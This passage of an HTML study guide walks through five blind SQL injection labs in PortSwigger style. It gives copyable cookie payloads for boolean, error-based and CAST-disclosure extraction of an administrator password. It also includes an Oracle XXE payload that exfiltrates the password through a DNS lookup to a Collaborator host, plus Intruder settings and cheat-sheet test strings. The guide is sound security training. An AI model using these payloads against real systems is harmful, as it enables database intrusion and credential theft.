+<div class="tc"><div class="tc-h"><span class="sn">2</span><h4>Prove Boolean Control</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl pay">TRUE TEST</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz' <span class="kw">AND</span> <span class="st">'1'</span>=<span class="st">'1</span></pre></div></div>
+<div class="f"><div class="fl pay">FALSE TEST</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz' <span class="kw">AND</span> <span class="st">'1'</span>=<span class="st">'2</span></pre></div></div>
+<div class="f"><div class="fl obs">EXPECTED</div><p>TRUE: "Welcome back" appears. FALSE: message disappears. You have established: SQL condition TRUE &#8594; Welcome back. SQL condition FALSE &#8594; No Welcome back.</p></div>
+<div class="f"><div class="fl pro">WHAT THIS PROVES</div><p>This is the foundation. We still cannot see database data, but we can ask the database TRUE/FALSE questions and observe the answer through the page.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">3</span><h4>Does the users Table Exist?</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl pay">PAYLOAD</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz' <span class="kw">AND</span> (<span class="kw">SELECT</span> <span class="st">'a'</span> <span class="kw">FROM</span> users <span class="kw">LIMIT</span> 1)=<span class="st">'a</span></pre></div></div>
+<div class="f"><div class="fl int">INTERPRETATION</div><p>If users contains a row, the subquery returns 'a', therefore 'a'='a' is TRUE. If Welcome back appears: indirect evidence that the query against users succeeded. You are effectively asking: "Database, can you successfully select something from users?"</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">4</span><h4>Does Administrator Exist?</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl pay">PAYLOAD</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz' <span class="kw">AND</span> (<span class="kw">SELECT</span> <span class="st">'a'</span> <span class="kw">FROM</span> users <span class="kw">WHERE</span> username=<span class="st">'administrator'</span>)=<span class="st">'a</span></pre></div></div>
+<div class="f"><div class="fl int">INTERPRETATION</div><p>If administrator exists: SELECT returns 'a', 'a'='a' is TRUE, Welcome back appears. You have progressed from "Does users exist?" to "Does users contain administrator?"</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">5</span><h4>Determine Password Length</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl pay">PAYLOADS</div><div class="cb"><div class="ct"><span class="la">Cookie - Test Each</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz' <span class="kw">AND</span> (<span class="kw">SELECT</span> <span class="st">'a'</span> <span class="kw">FROM</span> users <span class="kw">WHERE</span> username=<span class="st">'administrator'</span> <span class="kw">AND</span> LENGTH(password)&gt;1)=<span class="st">'a</span>
+TrackingId=xyz' <span class="kw">AND</span> (<span class="kw">SELECT</span> <span class="st">'a'</span> <span class="kw">FROM</span> users <span class="kw">WHERE</span> username=<span class="st">'administrator'</span> <span class="kw">AND</span> LENGTH(password)&gt;2)=<span class="st">'a</span>
+TrackingId=xyz' <span class="kw">AND</span> (<span class="kw">SELECT</span> <span class="st">'a'</span> <span class="kw">FROM</span> users <span class="kw">WHERE</span> username=<span class="st">'administrator'</span> <span class="kw">AND</span> LENGTH(password)&gt;3)=<span class="st">'a</span>
+... continue until FALSE ...</pre></div></div>
+<div class="f"><div class="fl int">INTERPRETATION</div><p>You are playing: "Is the password longer than N characters?" Eventually: LENGTH(password) &gt; 19 &#8594; TRUE, LENGTH(password) &gt; 20 &#8594; FALSE. Therefore length = 20.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">6</span><h4>Extract Individual Characters (Intruder)</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>20 positions x 36 possible characters means potentially hundreds of requests. Send the request to Intruder.</p></div>
+<div class="f"><div class="fl pay">PAYLOAD POSITION</div><div class="cb"><div class="ct"><span class="la">Cookie with Intruder Markers</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz' <span class="kw">AND</span> (<span class="kw">SELECT</span> SUBSTRING(password,<span style="color:var(--amber)">1</span>,1) <span class="kw">FROM</span> users <span class="kw">WHERE</span> username=<span class="st">'administrator'</span>)=<span class="st">'<span style="color:var(--amber)">&sect;a&sect;</span></span></pre></div></div>
+<div class="f"><div class="fl int">INTERPRETATION</div><p>SUBSTRING(password,1,1) means: password &#8594; start at position 1 &#8594; extract 1 character. If password begins with 'k', testing 'a' gives FALSE, testing 'k' gives TRUE.</p></div>
+<div class="f"><div class="fl act">INTRUDER CONFIG</div><p>Payloads: a-z, 0-9. Settings &#8594; Grep - Match: add "Welcome back". Start attack. The row where Welcome back matches = correct character. Then change position 1 to 2, 3, 4 ... through 20.</p></div>
+</div></div>
+
+<!-- Simulation 7: Character Extraction -->
+<div class="sc"><div class="sc-h"><h4>Simulation - Character Extraction</h4></div>
+<div class="sc-b">
+<div class="pw-g" id="pwGrid1">
+<div class="pw-c" data-pos="0">?</div><div class="pw-c" data-pos="1">?</div><div class="pw-c" data-pos="2">?</div><div class="pw-c" data-pos="3">?</div><div class="pw-c" data-pos="4">?</div>
+<div class="pw-c" data-pos="5">?</div><div class="pw-c" data-pos="6">?</div><div class="pw-c" data-pos="7">?</div><div class="pw-c" data-pos="8">?</div><div class="pw-c" data-pos="9">?</div>
+<div class="pw-c" data-pos="10">?</div><div class="pw-c" data-pos="11">?</div><div class="pw-c" data-pos="12">?</div><div class="pw-c" data-pos="13">?</div><div class="pw-c" data-pos="14">?</div>
+<div class="pw-c" data-pos="15">?</div><div class="pw-c" data-pos="16">?</div><div class="pw-c" data-pos="17">?</div><div class="pw-c" data-pos="18">?</div><div class="pw-c" data-pos="19">?</div>
+</div>
+<div class="sr" style="margin-top:10px"><button class="sb" onclick="simCharExtract()">Run Character Extraction</button></div>
+<div class="so" id="charOut">Click to simulate character-by-character extraction...</div>
+</div></div>
+
+<div class="ib why"><strong>WHAT THIS LAB TEACHES</strong>Blind SQLi is not "I can see database data." It is "I can make the application reveal whether statements about database data are TRUE or FALSE." Enough TRUE/FALSE answers can reconstruct a secret.</div>
+</div></div>
+<!-- LAB 2 -->
+<div class="lc" id="ps-lab2">
+<div class="lc-t"><h3>Lab 2: Blind SQL Injection with Conditional Errors</h3>
+<div class="lm">
+<span><b>Technique:</b> Error-based Boolean SQLi</span>
+<span><b>Injection Point:</b> TrackingId Cookie</span>
+<span><b>Signal:</b> HTTP 500 vs HTTP 200</span>
+<span><b>DBMS:</b> Oracle</span>
+<span><b>Objective:</b> Recover administrator password</span>
+</div></div>
+<div class="lc-b">
+
+<div class="tc"><div class="tc-h"><span class="sn">1</span><h4>Find the Injection Point</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Capture: <code>Cookie: TrackingId=xyz</code>. Send to Repeater.</p></div>
+<div class="f"><div class="fl pay">TEST</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz'</pre></div></div>
+<div class="f"><div class="fl obs">RESULT</div><p>You receive an error. The ' likely breaks the SQL string.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">2</span><h4>Build Valid Subquery - Identify Oracle</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl pay">TEST 1 - still errors</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz'||(<span class="kw">SELECT</span> <span class="st">''</span>)||'</pre></div></div>
+<div class="f"><div class="fl pay">TEST 2 - no error</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz'||(<span class="kw">SELECT</span> <span class="st">''</span> <span class="kw">FROM</span> dual)||'</pre></div></div>
+<div class="f"><div class="fl int">WHY DUAL?</div><p>This clue indicates the target is probably Oracle. Oracle traditionally expects SELECT statements to have a FROM clause, and dual is the conventional single-row utility table.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">3</span><h4>Prove SQL Execution</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl pay">TEST - nonexistent table causes error</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz'||(<span class="kw">SELECT</span> <span class="st">''</span> <span class="kw">FROM</span> not-a-real-table)||'</pre></div></div>
+<div class="f"><div class="fl obs">COMPARISON</div><p>SELECT '' FROM dual &#8594; No error. SELECT '' FROM nonexistent table &#8594; Error. This confirms our input is evaluated as SQL.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">4</span><h4>Verify users Table and Create Error Oracle</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl pay">VERIFY USERS</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz'||(<span class="kw">SELECT</span> <span class="st">''</span> <span class="kw">FROM</span> users <span class="kw">WHERE</span> ROWNUM = 1)||'</pre></div></div>
+<div class="f"><div class="fl pay">BOOLEAN ERROR ORACLE - TRUE</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz'||(<span class="kw">SELECT CASE WHEN</span> (1=1) <span class="kw">THEN</span> TO_CHAR(1/0) <span class="kw">ELSE</span> <span class="st">''</span> <span class="kw">END FROM</span> dual)||'</pre></div></div>
+<div class="f"><div class="fl pay">BOOLEAN ERROR ORACLE - FALSE</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz'||(<span class="kw">SELECT CASE WHEN</span> (1=2) <span class="kw">THEN</span> TO_CHAR(1/0) <span class="kw">ELSE</span> <span class="st">''</span> <span class="kw">END FROM</span> dual)||'</pre></div></div>
+<div class="f"><div class="fl int">INTERPRETATION</div><p>TRUE &#8594; calculate 1/0 &#8594; ERROR. FALSE &#8594; return '' &#8594; NO ERROR. We have manufactured a communication channel: TRUE &#8594; Error, FALSE &#8594; Normal.</p></div>
+</div></div>
+
+<!-- Simulation 6: Conditional Error Oracle -->
+<div class="sc"><div class="sc-h"><h4>Simulation - Conditional Error Oracle</h4></div>
+<div class="sc-b">
+<div class="sr">
+<button class="sb" onclick="simCondErr('true')">TRUE Condition</button>
+<button class="sb" onclick="simCondErr('false')">FALSE Condition</button>
+</div>
+<div class="so" id="condErrOut">Click a button to test a condition against the error oracle...</div>
+<div class="sf" id="condErrFlow" style="display:none">
+<div class="sn2">CASE condition</div><span class="sa">&rarr;</span>
+<div class="sn2" id="ceCalc">1/0</div><span class="sa">&rarr;</span>
+<div class="sn2" id="ceDb">Database error</div><span class="sa">&rarr;</span>
+<div class="sn2" id="ceHttp">HTTP 500</div>
+</div>
+<div class="ib key" style="margin-top:10px"><strong>SAME PRINCIPLE</strong>Same Boolean inference principle, different observable signal. Conditional Response: page content. Conditional Error: HTTP status code.</div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">5</span><h4>Check Administrator and Password Length</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl pay">CHECK ADMIN</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz'||(<span class="kw">SELECT CASE WHEN</span> (1=1) <span class="kw">THEN</span> TO_CHAR(1/0) <span class="kw">ELSE</span> <span class="st">''</span> <span class="kw">END FROM</span> users <span class="kw">WHERE</span> username=<span class="st">'administrator'</span>)||'</pre></div></div>
+<div class="f"><div class="fl pay">PASSWORD LENGTH</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz'||(<span class="kw">SELECT CASE WHEN</span> LENGTH(password)&gt;1 <span class="kw">THEN</span> TO_CHAR(1/0) <span class="kw">ELSE</span> <span class="st">''</span> <span class="kw">END FROM</span> users <span class="kw">WHERE</span> username=<span class="st">'administrator'</span>)||'</pre></div></div>
+<div class="f"><div class="fl obs">INTERPRETATION</div><p>Error &#8594; condition TRUE. No error &#8594; condition FALSE. Length 20 confirmed.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">6</span><h4>Extract Individual Characters (Intruder)</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl pay">PAYLOAD WITH MARKERS</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz'||(<span class="kw">SELECT CASE WHEN</span> SUBSTR(password,1,1)=<span class="st">'<span style="color:var(--amber)">&sect;a&sect;</span></span>' <span class="kw">THEN</span> TO_CHAR(1/0) <span class="kw">ELSE</span> <span class="st">''</span> <span class="kw">END FROM</span> users <span class="kw">WHERE</span> username=<span class="st">'administrator'</span>)||'</pre></div></div>
+<div class="f"><div class="fl act">INTRUDER CONFIG</div><p>Payloads: a-z, 0-9. Signal: HTTP 500 &#8594; correct character. HTTP 200 &#8594; incorrect. Then change SUBSTR(password,1,1) to position 2, 3... through 20.</p></div>
+</div></div>
+</div></div>
+<!-- LAB 3 -->
+<div class="lc" id="ps-lab3">
+<div class="lc-t"><h3>Lab 3: Visible Error-Based SQL Injection</h3>
+<div class="lm">
+<span><b>Technique:</b> CAST error data disclosure</span>
+<span><b>Injection Point:</b> TrackingId Cookie</span>
+<span><b>Signal:</b> Verbose DB error contains secret</span>
+<span><b>Objective:</b> Extract administrator password from error</span>
+</div></div>
+<div class="lc-b">
+
+<div class="tc"><div class="tc-h"><span class="sn">1</span><h4>Capture and Test</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl pay">TEST INJECTION</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=ogAZZfxtOKUELbuJ'</pre></div></div>
+<div class="f"><div class="fl obs">RESULT</div><p>Verbose response exposes the SQL query and indicates an unclosed string literal. Our input is inside single quotes in a SQL statement.</p></div>
+<div class="f"><div class="fl pay">REPAIR SYNTAX</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=ogAZZfxtOKUELbuJ'--</pre></div></div>
+<div class="f"><div class="fl obs">RESULT</div><p>Error disappears. The quote exits the string and -- comments out remaining SQL.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">2</span><h4>Experiment with CAST</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl pay">TEST 1 - AND needs Boolean</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=ogAZZfxtOKUELbuJ' <span class="kw">AND</span> <span class="kw">CAST</span>((<span class="kw">SELECT</span> 1) <span class="kw">AS</span> int)--</pre></div></div>
+<div class="f"><div class="fl pay">TEST 2 - proper Boolean</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=ogAZZfxtOKUELbuJ' <span class="kw">AND</span> 1=<span class="kw">CAST</span>((<span class="kw">SELECT</span> 1) <span class="kw">AS</span> int)--</pre></div></div>
+<div class="f"><div class="fl int">INTERPRETATION</div><p>SELECT 1 CAST to integer = 1. 1 = 1 is TRUE. The query is now valid.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">3</span><h4>Force CAST Error to Disclose Data</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl pay">MULTIPLE ROWS PROBLEM</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=ogAZZfxtOKUELbuJ' <span class="kw">AND</span> 1=<span class="kw">CAST</span>((<span class="kw">SELECT</span> username <span class="kw">FROM</span> users <span class="kw">LIMIT</span> 1) <span class="kw">AS</span> int)--</pre></div></div>
+<div class="f"><div class="fl pay">EXTRACT PASSWORD</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=ogAZZfxtOKUELbuJ' <span class="kw">AND</span> 1=<span class="kw">CAST</span>((<span class="kw">SELECT</span> password <span class="kw">FROM</span> users <span class="kw">LIMIT</span> 1) <span class="kw">AS</span> int)--</pre></div></div>
+<div class="f"><div class="fl int">WHAT HAPPENS INTERNALLY?</div><div class="dia">Secret database value
+        &#8595;
+Force invalid type conversion
+        &#8595;
+DBMS complains
+        &#8595;
+Error includes offending value
+        &#8595;
+Secret appears in HTTP response</div></div>
+<div class="f"><div class="fl obs">RESULT</div><p>The database attempts to convert the password to an integer. It fails. The verbose error reveals the value that could not be converted. That is the administrator password.</p></div>
+</div></div>
+</div></div>
+
+<!-- LAB 4 -->
+<div class="lc" id="ps-lab4">
+<div class="lc-t"><h3>Lab 4: Blind SQL Injection with Out-of-Band Interaction</h3>
+<div class="lm">
+<span><b>Technique:</b> OOB DNS/HTTP via Oracle XML</span>
+<span><b>Injection Point:</b> TrackingId Cookie</span>
+<span><b>Signal:</b> Burp Collaborator interaction</span>
+<span><b>Objective:</b> Demonstrate external interaction from SQL execution</span>
+</div></div>
+<div class="lc-b">
+
+<div class="ib why"><strong>WHY OOB?</strong>The application gives us essentially nothing useful through its normal HTTP response. The SQL query executes asynchronously. Boolean page differences will not help. Errors will not help. Timing may not help. We need another communication channel.</div>
+
+<div class="sc"><div class="sc-h"><h4>Simulation - OOB SQLi</h4></div>
+<div class="sc-b">
+<div class="sf">
+<div class="sn2">Browser</div><span class="sa">&rarr;</span>
+<div class="sn2">Vulnerable Application</div><span class="sa">&rarr;</span>
+<div class="sn2">Database</div><span class="sa">&rarr;</span>
+<div class="sn2 hi">External DNS/HTTP</div><span class="sa">&rarr;</span>
+<div class="sn2">Burp Collaborator</div>
+</div>
+<div class="ib key" style="margin-top:10px"><strong>OOB IDEA</strong>Instead of: Target &#8594; HTTP response &#8594; attacker, we make the target initiate an external interaction: Target &#8594; DNS/HTTP request &#8594; Burp Collaborator.</div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">7</span><h4>Obtain Collaborator Payload</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>In Burp Professional, use Burp Collaborator to obtain a unique Collaborator domain. For the Academy lab, use its default public Collaborator infrastructure.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">8</span><h4>Inject OOB Payload</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl pay">PAYLOAD</div><div class="cb"><div class="ct"><span class="la">Oracle XML/External Entity Payload</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=x'+UNION+SELECT+EXTRACTVALUE(xmltype('&lt;?xml+version="1.0"+encoding="UTF-8"?&gt;&lt;!DOCTYPE+root+[+&lt;!ENTITY+%25+remote+SYSTEM+"http://<span style="color:var(--amber)">BURP-COLLABORATOR-SUBDOMAIN</span>/"&gt;+%25remote;]&gt;'),'/l')+FROM+dual--</pre></div></div>
+<div class="f"><div class="fl act">ACTION</div><p>Right-click the placeholder and use: Insert Collaborator payload.</p></div>
+<div class="f"><div class="fl int">INTERPRETATION</div><div class="dia">SQL injection
+     &#8595;
+UNION SELECT
+     &#8595;
+Oracle XML processing
+     &#8595;
+External entity references Collaborator domain
+     &#8595;
+Server resolves external hostname
+     &#8595;
+DNS interaction arrives at Collaborator</div></div>
+<div class="f"><div class="fl pro">WHAT THIS PROVES</div><p>Not: "I dumped the users table." Only: "My injected database expression caused an observable out-of-band interaction."</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">9</span><h4>Check Collaborator</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Go to Collaborator: Poll now. If you receive the expected interaction, the lab is solved.</p></div>
+</div></div>
+</div></div>
+<!-- LAB 5 -->
+<div class="lc" id="ps-lab5">
+<div class="lc-t"><h3>Lab 5: Blind SQL Injection with Out-of-Band Data Exfiltration</h3>
+<div class="lm">
+<span><b>Technique:</b> OOB + data embedded in hostname</span>
+<span><b>Injection Point:</b> TrackingId Cookie</span>
+<span><b>Signal:</b> Database value in DNS/HTTP hostname</span>
+<span><b>Objective:</b> Recover administrator password via external interaction</span>
+</div></div>
+<div class="lc-b">
+
+<div class="ib why"><strong>OOB INTERACTION vs OOB EXFILTRATION</strong>Lab 4: Target &#8594; collaborator.example (proves interaction only). Lab 5: Target &#8594; SECRET.collaborator.example (external request carries database data).</div>
+
+<div class="sc"><div class="sc-h"><h4>Simulation - OOB Data Exfiltration</h4></div>
+<div class="sc-b">
+<div class="sf">
+<div class="sn2">Database secret</div><span class="sa">&rarr;</span>
+<div class="sn2 hi" id="oobSecret">secret123</div><span class="sa">&rarr;</span>
+<div class="sn2">secret123.&lt;collaborator-domain&gt;</div><span class="sa">&rarr;</span>
+<div class="sn2">DNS lookup</div><span class="sa">&rarr;</span>
+<div class="sn2">Collaborator observes subdomain</div>
+</div>
+<div class="ib key" style="margin-top:10px"><strong>EXFILTRATION MECHANISM</strong>The administrator password is concatenated into a hostname. DNS resolution carries the secret to the attacker's Collaborator server.</div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">10</span><h4>Inject Exfiltration Payload</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl pay">PAYLOAD</div><div class="cb"><div class="ct"><span class="la">Oracle OOB Exfiltration Payload</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=x'+UNION+SELECT+EXTRACTVALUE(xmltype('&lt;?xml+version="1.0"+encoding="UTF-8"?&gt;&lt;!DOCTYPE+root+[+&lt;!ENTITY+%25+remote+SYSTEM+"http://<span style="color:var(--green)">'||(SELECT+password+FROM+users+WHERE+username='administrator')||'</span>.BURP-COLLABORATOR-SUBDOMAIN/"&gt;+%25remote;]&gt;'),'/l')+FROM+dual--</pre></div></div>
+<div class="f"><div class="fl int">KEY PORTION</div><div class="dia">(SELECT password FROM users WHERE username='administrator')
+        ||
+    Collaborator domain
+
+If password = secret123, the constructed hostname becomes:
+    secret123.&lt;your-collaborator-domain&gt;</div></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">11</span><h4>Poll Collaborator and Recover Password</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Go to Collaborator: Poll now. Because the query is asynchronous, you may need to wait briefly and poll again.</p></div>
+<div class="f"><div class="fl obs">INSPECT</div><p>Look at DNS/HTTP interactions. For DNS: inspect the complete queried domain. For HTTP: inspect the Host header. You should find: <code>&lt;administrator-password&gt;.&lt;collaborator-domain&gt;</code></p></div>
+<div class="f"><div class="fl pro">RESULT</div><p>Extract the password and log in as: <code>username: administrator</code>, <code>password: recovered value</code>.</p></div>
+</div></div>
+</div></div>
+
+<!-- PUTTING ALL FIVE LABS TOGETHER -->
+<h3 class="sb">Putting All Five Labs Together</h3>
+<div class="ib key"><strong>THE PROGRESSION</strong>The five labs are not five sets of SQL payloads. They are five ways an attacker can obtain information from a SQL injection point.</div>
+
+<table class="ctbl"><tr><th>Lab</th><th>Can SQL output be seen?</th><th>Attacker's oracle/channel</th></tr>
+<tr><td>Conditional Responses</td><td>No</td><td>Welcome back</td></tr>
+<tr><td>Conditional Errors</td><td>No</td><td>Error vs no error</td></tr>
+<tr><td>Visible Error-Based</td><td>Indirectly</td><td>Secret embedded in verbose DB error</td></tr>
+<tr><td>OOB Interaction</td><td>No</td><td>DNS/HTTP interaction</td></tr>
+<tr><td>OOB Exfiltration</td><td>No</td><td>Database value embedded in DNS/HTTP interaction</td></tr></table>
+
+<div class="dia">             SQL INJECTION
+                    |
+                    v
+       Can I see query output?
+                    |
+                   NO
+                    |
+          What can I observe?
+                    |
+       +------------+-------------+
+       |            |             |
+   Page content    Errors       External
+       |            |          interaction
+       v            v             |
+ TRUE/FALSE      TRUE/FALSE       v
+                               DNS / HTTP
+                                   |
+                                   v
+                         Can data be embedded?
+                                   |
+                                  YES
+                                   |
+                                   v
+                           OOB EXFILTRATION</div>
+
+<div class="ib why"><strong>ATTACKER MINDSET TO RETAIN</strong>When they find an SQL injection point, the question should not immediately be "Which payload do I copy?" It should be: "What observable effect can I make the database produce?" If results appear directly, use them. If not: Does TRUE/FALSE change page content? &#8594; Conditional-response SQLi. Does TRUE/FALSE control an error? &#8594; Conditional-error SQLi. Does the error expose evaluated values? &#8594; Visible error-based SQLi. Can execution affect response timing? &#8594; Time-based blind SQLi. Does execution happen asynchronously with no useful HTTP signal? &#8594; Can I trigger external DNS/HTTP? &#8594; OOB SQLi. Can I put database values into that external interaction? &#8594; OOB data exfiltration.</div>
+<!-- 11 MENTAL MODELS -->
+<h2 class="st" id="mental">11 - Comparison and Mental Models</h2>
+<h3 class="sb">The Complete Attacker Decision Tree</h3>
+<div class="dia">                    USER INPUT
+                        |
+                        v
+                 WEB APPLICATION
+                        |
+            +-----------+-----------+
+            |                       |
+            v                       v
+      SAFE HANDLING             UNSAFE HANDLING
+            |                       |
+            v                       v
+      Input remains             Input changes
+          DATA                  QUERY LOGIC
+            |                       |
+            v                       v
+      Expected query              SQLi /
+         behaviour               NoSQLi</div>
+
+<h3 class="sb">Practical Progression</h3>
+<div class="dia">LOW SQLi
+"Can I change query logic?"
+
+        &#8595;
+
+UNION
+"Can I retrieve unintended information?"
+
+        &#8595;
+
+MEDIUM
+"Can I manipulate the HTTP request directly?"
+
+        &#8595;
+
+HIGH
+"Does changing the input mechanism actually remove SQLi?"
+
+        &#8595;
+
+BLIND
+"What if query output is not displayed?"
+
+        &#8595;
+
+BOOLEAN
+"Can TRUE/FALSE behaviour leak information?"
+
+        &#8595;
+
+TIME-BASED
+"Can response time become my signal?"
+
+        &#8595;
+
+SQLMAP
+"Can these tests be automated?"
+
+        &#8595;
+
+NoSQL
+"What happens when the database is not relational?"
+
+        &#8595;
+
+NoSQL Injection
+"Different query language/model,
+same fundamental trust-boundary problem."</div>
+
+<h3 class="sb">Real-World Relevance</h3>
+
+<div class="ib why"><strong>SQL INJECTION - E-Commerce</strong>An e-commerce application receives: <code>product_id=42</code>. The developer expects a product identifier. Vulnerability occurs when the value becomes part of SQL syntax instead of remaining data.</div>
+
+<div class="ib why"><strong>AUTHENTICATION BYPASS</strong>Unsafe login-query construction allows query semantics to be manipulated. If the login query concatenates user input directly, the attacker can alter the WHERE clause to always return TRUE, bypassing authentication entirely.</div>
+
+<div class="ib why"><strong>COOKIE SQL INJECTION</strong>Cookies are user-controlled input too. Browser &#8594; Cookie &#8594; Server &#8594; Database query. If the server places cookie values into SQL queries unsafely, injection is possible through the cookie.</div>
+
+<div class="ib why"><strong>API SQL INJECTION</strong>SQLi can occur in: GET parameters, POST bodies, JSON payloads, Cookies, HTTP headers, hidden fields, API parameters. The injection point is wherever the application takes user input and places it into a SQL query.</div>
+
+<div class="ib why"><strong>BLIND SQLI - ANALYTICS</strong>A realistic analytics/tracking scenario: the database result may not be displayed, but response behavior can still act as an oracle. Even without seeing data directly, TRUE/FALSE responses leak information over many requests.</div>
+
+<div class="ib why"><strong>OOB SQLI - ASYNC JOBS</strong>A backend job executes asynchronously and the attacker cannot observe useful HTTP response differences. The only observable signal is an external DNS/HTTP interaction triggered by the SQL injection.</div>
+<!-- 12 CHEAT SHEET -->
+<h2 class="st" id="cheat">12 - SQLMap Command Cheat Sheet</h2>
+<p>All commands and payloads from the successful Medium practical.</p>
+
+<h4 class="sm">SQLi Testing</h4>
+<div class="cb"><div class="ct"><span class="la">Basic Condition Test</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>1' OR '1'='1'#</pre></div>
+<div class="cb"><div class="ct"><span class="la">UNION Select</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>' UNION SELECT user, password FROM users -- #</pre></div>
+<div class="cb"><div class="ct"><span class="la">Blind Boolean Test</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>111' OR 1=1-- -</pre></div>
+<div class="cb"><div class="ct"><span class="la">Time-Based Test</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>1' AND SLEEP(5)#</pre></div>
+
+<h4 class="sm">SQLMap Setup</h4>
+<div class="cb"><div class="ct"><span class="la">Verify Python</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>python --version</pre></div>
+<div class="cb"><div class="ct"><span class="la">Verify Git</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>git --version</pre></div>
+<div class="cb"><div class="ct"><span class="la">Clone SQLMap</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>cd $HOME\Desktop
+git clone --depth 1 https://github.com/sqlmapproject/sqlmap.git
+cd sqlmap</pre></div>
+<div class="cb"><div class="ct"><span class="la">Verify SQLMap Version</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>python .\sqlmap.py --version</pre></div>
+<div class="cb"><div class="ct"><span class="la">Create Lab Directory</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>mkdir C:\SQLi-Lab</pre></div>
